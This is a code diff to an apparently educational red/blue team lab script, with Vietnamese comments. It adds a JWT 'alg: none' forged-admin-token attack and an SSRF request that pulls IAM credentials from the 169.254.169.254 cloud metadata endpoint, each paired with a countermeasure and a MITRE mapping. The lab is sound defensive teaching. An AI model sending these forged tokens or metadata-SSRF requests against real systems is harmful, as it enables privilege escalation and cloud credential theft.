@@ -221,7 +221,26 @@ async function runScenario(mode) {
       countermeasure: "Bật X-Frame-Options: DENY, X-Content-Type-Options: nosniff và Referrer-Policy: no-referrer.",
     });
 
-    // STAGE 4: Persistence — Webshell Upload + GuardFolder SHA-256 FIM Verification (CEH Lecture 3)
+    // STAGE 3C: JWT alg:none Privilege Escalation
+    const b64u = (obj) => Buffer.from(JSON.stringify(obj)).toString("base64url");
+    const forgedJwt = `${b64u({ alg: "none", typ: "JWT" })}.${b64u({ user: "attacker", role: "admin" })}.`;
+    const jwtRes = await fetch(`${url}/api/admin`, {
+      headers: { Authorization: `Bearer ${forgedJwt}` },
+    });
+    const jwtBody = await jwtRes.text();
+    const jwtEscalated = jwtRes.status === 200 && jwtBody.includes("ADMIN_PRIVILEGE_ESCALATED");
+    stages.push({
+      stage: "Stage 3C — JWT 'alg: none' Privilege Escalation",
+      killChain: "Privilege Escalation (Modern AppSec)",
+      mitre: "T1078",
+      defenseLayer: "Cryptographic JWT Algorithm Pinning (HS256)",
+      attackSucceeded: jwtEscalated,
+      evidence: `GET /api/admin (Bearer alg:none) -> HTTP ${jwtRes.status} (${jwtEscalated ? "Leo thang quyền Admin không cần chữ ký!" : "Bị từ chối 401 — bắt buộc chữ ký HMAC-SHA256"})`,
+      httpTrace: { request: "GET /api/admin (Authorization: Bearer eyJhbGciOiJub25lIn0...)", status: jwtRes.status, bodyPreview: jwtBody.slice(0, 160) },
+      countermeasure: "Khóa cứng whitelist thuật toán ký (algorithms: ['HS256'/'RS256']), tuyệt đối từ chối 'alg: none'.",
+    });
+
+    // STAGE 4A: Persistence — Webshell Upload + GuardFolder SHA-256 FIM Verification (CEH Lecture 3)
     const uploadRes = await fetch(`${url}/upload`, {
       method: "POST",
       headers: { "Content-Type": "application/json" },
@@ -232,7 +251,7 @@ async function runScenario(mode) {
     const fimDiff = diffHashes(baselineHashes, afterHashes);
     const webshellDropped = uploadRes.status === 201 && fimDiff.added.includes("shell.php");
     stages.push({
-      stage: "Stage 4 — Persistence (Webshell Upload + FIM)",
+      stage: "Stage 4A — Persistence (Webshell Upload + FIM)",
       killChain: "Installation / Persistence (CEH Bài 3)",
       mitre: "T1505.003",
       defenseLayer: "Upload Allowlist + File Integrity Monitoring",
@@ -242,6 +261,23 @@ async function runScenario(mode) {
         : `Upload shell.php bị chặn (HTTP ${uploadRes.status}) -> FIM xác nhận webroot nguyên vẹn (0 thay đổi)`,
       httpTrace: { request: "POST /upload (filename=shell.php)", status: uploadRes.status, bodyPreview: uploadBody.slice(0, 140) },
       countermeasure: "Chỉ cho phép đuôi tệp an toàn (.png/.jpg/.txt), tắt thực thi script trong thư mục upload và bật GuardFolder FIM.",
+    });
+
+    // STAGE 4B: Cloud Metadata SSRF Credential Theft (169.254.169.254)
+    const ssrfUrl = "http://169.254.169.254/latest/meta-data/iam/security-credentials/prod-role";
+    const ssrfPath = `/api/webhook-preview?url=${encodeURIComponent(ssrfUrl)}`;
+    const ssrfRes = await fetch(`${url}${ssrfPath}`);
+    const ssrfBody = await ssrfRes.text();
+    const ssrfLeaked = ssrfRes.status === 200 && ssrfBody.includes("AccessKeyId");
+    stages.push({
+      stage: "Stage 4B — Cloud Metadata SSRF (169.254.169.254)",
+      killChain: "Credential Access / Cloud Pivot",
+      mitre: "T1552.005",
+      defenseLayer: "SSRF Private/Link-Local IP Blacklist & IMDSv2",
+      attackSucceeded: ssrfLeaked,
+      evidence: `GET /api/webhook-preview?url=169.254.169.254 -> HTTP ${ssrfRes.status} (${ssrfLeaked ? "Đánh cắp IAM Temporary Role Key!" : "Bị chặn 403 — từ chối dải link-local 169.254.0.0/16"})`,
+      httpTrace: { request: `GET ${ssrfPath}`, status: ssrfRes.status, bodyPreview: ssrfBody.slice(0, 160) },
+      countermeasure: "Chặn toàn bộ IP nội bộ/link-local (169.254.0.0/16, RFC1918) trước khi gọi outbound HTTP và bắt buộc AWS IMDSv2.",
     });
 
     // STAGE 5: Blue Team SIEM Detection via SentinelLog
@@ -318,4 +354,33 @@ table{width:100%;border-collapse:collapse;font-size:13px;margin-top:16px}th,td{b
 </body></html>`;
 }
 
-module.exports = { runScenario, runFullComparison, renderReportHtml };
+function renderNavigatorLayer(comp) {
+  const techniques = [];
+  const seen = new Set();
+  for (let i = 0; i < comp.before.stages.length; i++) {
+    const b = comp.before.stages[i];
+    const a = comp.after.stages[i];
+    for (const rawId of String(b.mitre).split("/")) {
+      const tid = rawId.trim();
+      if (!/^T\d{4}/.test(tid) || seen.has(tid)) continue;
+      seen.add(tid);
+      const mitigated = !a.attackSucceeded;
+      techniques.push({
+        techniqueID: tid,
+        score: mitigated ? 100 : 0,
+        color: mitigated ? "#22c55e" : "#ef4444",
+        comment: `${b.stage} -> Before: ${b.attackSucceeded ? "EXPLOITED" : "BLOCKED"}, After: ${a.attackSucceeded ? "EXPLOITED" : "BLOCKED"}`,
+        enabled: true,
+      });
+    }
+  }
+  return {
+    name: "RedBlue-Lab Defense-in-Depth Coverage (11 Stages)",
+    versions: { attack: "14", navigator: "4.9.1", layer: "4.5" },
+    domain: "enterprise-attack",
+    description: `RedBlue-Lab Before vs After Hardening Validation (${comp.generatedAt})`,
+    techniques,
+  };
+}
+
+module.exports = { runScenario, runFullComparison, renderReportHtml, renderNavigatorLayer };
